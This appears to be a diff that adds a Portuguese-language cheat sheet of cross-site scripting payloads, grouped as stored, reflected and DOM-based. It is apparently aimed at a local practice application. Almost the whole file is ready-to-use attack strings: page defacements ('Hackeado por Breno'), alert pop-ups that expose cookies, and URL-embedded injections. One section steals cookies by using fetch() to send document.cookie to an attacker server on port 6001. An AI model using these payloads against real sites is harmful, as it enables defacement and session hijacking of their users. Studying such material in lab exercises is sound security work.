@@ -1,0 +1,39 @@
+###XSS Armazenado e Refletido (campo de comentário ou busca)
+Visuais, sem popup:
+
+<script>document.body.style.background='red'</script>
+<script>document.body.style.background='lime'</script>
+<script>document.title='Página comprometida'</script>
+<script>document.body.innerHTML='<h1 style="color:red">Hackeado por Breno</h1>'</script>
+<script>document.body.style.transform='rotate(180deg)'</script>
+
+Com popup (alert), caso o navegador não esteja bloqueando:
+
+<script>alert('XSS armazenado')</script>
+<script>alert(document.cookie)</script>
+<script>alert('Site vulnerável: ' + document.domain)</script>
+
+###Variações de sintaxe:
+
+<img src=x onerror="document.title='XSS via img'">
+<svg onload="document.body.style.background='orange'">
+<body onload="alert('XSS via body')">
+<iframe src="javascript:alert('XSS via iframe')"></iframe>
+
+###Roubo de cookie (comentário, indo para o servidor atacante):
+
+<script>fetch('http://127.0.0.1:6001/roubar?cookie=' + document.cookie)</script>
+<img src=x onerror="fetch('http://127.0.0.1:6001/roubar?cookie=' + document.cookie)">
+<svg onload="fetch('http://127.0.0.1:6001/roubar?cookie=' + document.cookie)">
+
+###XSS Refletido:
+
+http://127.0.0.1:5000/busca?termo=<script>document.title='XSS+refletido'</script>
+http://127.0.0.1:5000/busca?termo=<script>document.body.style.background='lime'</script>
+http://127.0.0.1:5000/busca?termo=<img src=x onerror=document.title='via+img'>
+
+###XSS baseado em DOM:
+
+http://127.0.0.1:5000/saudacao#<svg onload=document.body.style.background='red'>
+http://127.0.0.1:5000/saudacao#<svg onload=document.title='XSS+DOM+funcionou'>
+http://127.0.0.1:5000/saudacao#<img src=x onerror=document.body.innerHTML='<h2>Invadido via DOM</h2>'>
